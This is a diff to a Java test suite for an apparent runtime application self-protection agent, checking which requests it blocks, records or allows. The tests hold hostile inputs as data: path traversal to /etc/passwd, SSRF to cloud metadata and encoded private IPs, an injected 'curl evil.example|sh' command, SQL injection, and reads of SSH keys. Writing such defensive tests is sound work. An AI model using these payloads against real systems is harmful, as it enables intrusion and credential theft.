@@ -11,6 +11,7 @@ import static io.ohmyrasp.agent.core.Seen.include;
 import static io.ohmyrasp.agent.core.Seen.list;
 import static io.ohmyrasp.agent.core.Seen.load;
 import static io.ohmyrasp.agent.core.Seen.loadLibrary;
+import static io.ohmyrasp.agent.core.Seen.loadSent;
 import static io.ohmyrasp.agent.core.Seen.query;
 import static io.ohmyrasp.agent.core.Seen.read;
 import static io.ohmyrasp.agent.core.Seen.redirect;
@@ -283,7 +284,7 @@ class JudgeTest {
     void theClientMayNotShowTheLoginAnotherPage() {
       for (String path : new String[] {
           "/xxx/..;/admin/", "/./admin", "/geo/../dataease/api", "/console/css/%252e%252e%252fconsole.portal", "/%2e/WEB-INF/web.xml",
-          "/setup/setup-s/%u002e%u002e/%u002e%u002e/log.jsp", "/theme/META-INF/%c0%ae%c0%ae/%c0%ae%c0%ae/x", "/%2F%2F..%2F..%2Fetc%2Fpasswd",
+          "/setup/setup-s/%u002e%u002e/%u002e%u002e/log.jsp", "/setup/setup-s/%2>%2>/%2>%2>/log.jsp", "/theme/META-INF/%c0%ae%c0%ae/%c0%ae%c0%ae/x", "/%2F%2F..%2F..%2Fetc%2Fpasswd",
           "/static/..%5c..%5cwindows/win.ini", "/permit/%0aany", "/.%00/WEB-INF/web.xml", "/app/rest/users;.js", "/actuator/env;a=b.css"}) {
         serve(path).isBlocked(Choice.MISLEAD_CHECK);
       }
@@ -293,7 +294,7 @@ class JudgeTest {
     void ordinaryPathsMayBeAsked() {
       for (String path : new String[] {
           "/", "", "/index.jsp;jsessionid=0A1B2C.node0", "//admin", "/@scope%2Fname", "/job/a%20b/lastBuild/", "/compare/v1..v2", "/a/...", "/.well-known/x",
-          "/files/50%25%20off.pdf", "/route/13.38,52.51;13.39,52.52", "/caf%C3%A9/%E4%B8%AD.html", "/a%3Bb.js", "/100%"}) {
+          "/files/50%25%20off.pdf", "/route/13.38,52.51;13.39,52.52", "/caf%C3%A9/%E4%B8%AD.html", "/a%3Bb.js", "/100%", "/100%/a", "/50%.txt", "/a%zz/b", "/20%-30%/c"}) {
         serve(path).isAllowed();
       }
     }
@@ -497,6 +498,7 @@ class JudgeTest {
     void theRequestMayNotLeaveTheDirectory() {
       read("/data/files/../../etc/passwd").sends("query name", "../../etc/passwd").writes("/data/files/").isBlocked(Choice.READ_PRIVATE);
       read("/etc/passwd").sends("query name", "../../../etc/passwd").isBlocked(Choice.READ_PRIVATE);
+      read("/srv/shop/files/../../../../etc/passwd").sends("query name", "../../../../etc/passwd").isBlocked(Choice.READ_PRIVATE);
       read("/etc/passwd").sends("query file", "/etc/passwd").isBlocked(Choice.READ_PRIVATE);
       list("/etc").sends("query dir", "/etc").isBlocked(Choice.READ_PRIVATE);
       write("/srv/out/../../home/app/.profile2").interprets(Content.Kind.ARCHIVE, "../../home/app/.profile2").writes("/srv/out/")
@@ -639,6 +641,7 @@ class JudgeTest {
     @Test
     void aStrangerMayNotReachIntoThePrivateNetwork() {
       connect("http://10.1.2.3:8080/internal").sends("query url", "http://10.1.2.3:8080/internal").isBlocked(Choice.CONNECT_PRIVATE);
+      connect("http://167838211:8080/internal").sends("query host", "167838211").isBlocked(Choice.CONNECT_PRIVATE);
       redirect("http://evil.example/", "10.1.2.3").sends("query url", "http://evil.example/").isBlocked(Choice.CONNECT_PRIVATE);
       // The place where the whole company logs in has a name that everybody may send.
       connect("https://login.corp.example/token", "192.168.0.9").sends("query iss", "https://login.corp.example").isRecorded(Choice.CONNECT_PRIVATE);
@@ -652,8 +655,31 @@ class JudgeTest {
       connect("tcp://127.0.0.1:3888").sends("message", "server.1=127.0.0.1:2888:3888;2181").sends("message", "127.0.0.1:3888").byPeer().fromHere().isAllowed();
       connect("tcp://10.1.2.3:3888").sends("message", "10.1.2.3:3888").byPeer().fromNearby().isAllowed();
       // This machine, for somebody on another one, is a place that he cannot reach.
-      connect("tcp://127.0.0.1:3888").sends("message", "127.0.0.1:3888").byPeer().fromNearby().isBlocked(Choice.CONNECT_INSIDE);
+      connect("tcp://127.0.0.1:3888").sends("message", "127.0.0.1:3888").byPeer().fromNearby().isRecorded(Choice.CONNECT_INSIDE);
       connect("ldap://127.0.0.1:1389/a").sends("message", "ldap://127.0.0.1:1389/a").byPeer().fromHere().isBlocked(Choice.CONNECT_INSIDE);
+    }
+
+    @Test
+    void namingAServerIsNotAskingIt() {
+      connect("tcp://localhost:25").sends("form mail.host", "localhost").isRecorded(Choice.CONNECT_INSIDE);
+      connect("tcp://127.0.0.1:3306").sends("body", "jdbc:mysql://127.0.0.1:3306/shop?user=a").isRecorded(Choice.CONNECT_INSIDE);
+      connect("tcp://localhost:25").sends("form mail.host", "localhost").byStranger().isBlocked(Choice.CONNECT_INSIDE);
+      connect("tcp://127.0.0.1:9200").sends("query url", "http://127.0.0.1:9200/_shutdown").byUser().isBlocked(Choice.CONNECT_INSIDE);
+      connect("http://127.0.0.1:8983/solr/select").sends("query shards", "127.0.0.1:8983/solr").isBlocked(Choice.CONNECT_INSIDE);
+      connect("tcp://169.254.169.254:80").sends("form host", "169.254.169.254").isBlocked(Choice.CONNECT_INSIDE);
+      connect("file:/proc/self/fd/3").sends("parameter @type", "file:/proc/self/fd/3").isBlocked(Choice.CONNECT_INSIDE);
+      connect("tcp://rebind.example:80", "169.254.169.254").sends("form host", "rebind.example").isBlocked(Choice.CONNECT_INSIDE);
+    }
+
+    @Test
+    void aClientNearbyMayAskTheProgramToCallItself() {
+      String page = "http://127.0.0.1:8012/demo/a.docx";
+      connect(page).sends("query url", page).fromNearby().at(8012).isRecorded(Choice.CONNECT_INSIDE);
+      connect("http://localhost/a.docx").sends("query url", "http://localhost/a.docx").byStranger().fromNearby().at(80).isRecorded(Choice.CONNECT_INSIDE);
+      connect(page).sends("query url", page).fromNearby().at(8080).isBlocked(Choice.CONNECT_INSIDE);
+      connect(page).sends("query url", page).at(8012).isBlocked(Choice.CONNECT_INSIDE);
+      connect("gopher://127.0.0.1:8012/_a").sends("query url", "gopher://127.0.0.1:8012/_a").fromNearby().at(8012).isBlocked(Choice.CONNECT_INSIDE);
+      connect("http://169.254.169.254/latest").sends("query url", "http://169.254.169.254/latest").fromNearby().at(80).isBlocked(Choice.CONNECT_INSIDE);
     }
 
     @Test
@@ -666,6 +692,44 @@ class JudgeTest {
       connect("http://user-service/api/1", "10.2.3.4").sends("query app", "user-service").isAllowed();
       connect("http://user-service/api/1", "127.0.0.1").sends("query app", "user-service").isAllowed();
       resolve("127.0.0.1").sends("header x-forwarded-for", "127.0.0.1").isAllowed();
+    }
+  }
+
+  /** Programs keep what one request says, and work with it when a timer or somebody else's request comes. */
+  @Nested
+  @DisplayName("What was sent before")
+  class Before {
+
+    @Test
+    void setsAProgramUpWhenItLetThePersonIn() {
+      start("/opt/maven/bin/mvn", "package").sends("form home", "/opt/maven").byUser().before().isRecorded(Choice.START_PROGRAM);
+      start("sh", "-c", "make all && ./deploy.sh").sends("form step", "make all && ./deploy.sh").byUser().before().isRecorded(Choice.RUN_SCRIPT);
+      read("/home/ci/.ssh/id_rsa").sends("form key", "/home/ci/.ssh/id_rsa").byUser().before().isRecorded(Choice.READ_PRIVATE);
+      load("ldap://ldap.corp.example:389/ou=people").sends("form server", "ldap://ldap.corp.example:389").byUser().before().isRecorded(Choice.LOAD_CODE);
+      connect("http://localhost:9200/_search").sends("form url", "http://localhost:9200").byUser().before().isRecorded(Choice.CONNECT_INSIDE);
+    }
+
+    @Test
+    void isStillTheWordOfAStranger() {
+      start("sh", "-c", "touch /tmp/x").sends("body", "touch /tmp/x").before().isBlocked(Choice.RUN_SCRIPT);
+      start("/tmp/x/run").sends("form tool", "/tmp/x/run").byStranger().before().isBlocked(Choice.START_PROGRAM);
+      read("/etc/passwd").sends("body", "@/etc/passwd").before().isBlocked(Choice.READ_PRIVATE);
+    }
+
+    @Test
+    void isCodeWhenItIsAnArchiveOfClasses() {
+      loadSent("/opt/app/plugins/a.jar").byStranger().isBlocked(Choice.RUN_SCRIPT);
+      loadSent("/opt/app/plugins/a.jar").byUser().isRecorded(Choice.RUN_SCRIPT);
+      // Some servers run the programs that people send them, and some of those have no login at all.
+      loadSent("/tmp/flink-web-upload/job.jar").isRecorded(Choice.RUN_SCRIPT);
+      loadSent("/tmp/blobStore/blob_p-1").byPeer().isAllowed();
+    }
+
+    @Test
+    void doesNotBecomeAPartOfACommand() {
+      start("sh", "-c", "backup shop;curl evil.example|sh").sends("form name", "shop;curl evil.example|sh").byUser().before().isBlocked(Choice.COMMAND_GRAMMAR);
+      sql("SELECT * FROM t WHERE name = '' OR 1=1 --'").sends("form name", "' OR 1=1 --").byUser().before().isBlocked(Choice.QUERY_GRAMMAR);
+      write("/opt/app/../../etc/cron.d/x").sends("form name", "../../etc/cron.d/x").byUser().before().isBlocked(Choice.WRITE_RUNNABLE);
     }
   }
 
@@ -700,7 +764,7 @@ class JudgeTest {
       connect("http://127.0.0.1:9200/_search").sends("header host", "127.0.0.1:8080").isAllowed();
       connect("http://127.0.0.1:8080/status").sends("header host", "127.0.0.1:8080").isAllowed();
       connect("http://169.254.169.254/latest").sends("header host", "169.254.169.254").isBlocked(Choice.CONNECT_INSIDE);
-      connect("tcp://127.0.0.1:9200").sends("header host", "127.0.0.1:9200").sends("form host", "127.0.0.1").isBlocked(Choice.CONNECT_INSIDE);
+      connect("tcp://127.0.0.1:9200").sends("header host", "127.0.0.1:9200").sends("form host", "127.0.0.1").isRecorded(Choice.CONNECT_INSIDE);
       connect("http://localhost:9200/_shutdown").sends("query url", "localhost:9200/_shutdown").isBlocked(Choice.CONNECT_INSIDE);
       // Two files on one disk begin alike.
       connect("file:/home/ci/.m2/woodstox.jar").sends("body", "<url>file:///home/ci/plugins/</url>").isAllowed();
@@ -787,7 +851,7 @@ class JudgeTest {
   @Test
   void anExplanationSaysWhoDecidedWhat() {
     assertEquals("The request (query host) decided the grammar of a command, or an option that runs code, with \"8.8.8.8; id\" in "
-            + "\"ping -c 1 8.8.8.8; id\". Blocked.",
+            + "\"ping -c 1 8.8.8.8; id\".",
         start("sh", "-c", "ping -c 1 8.8.8.8; id").sends("query host", "8.8.8.8; id").writes("sh", "-c", "ping -c 1 ").judged().explain());
   }
 }
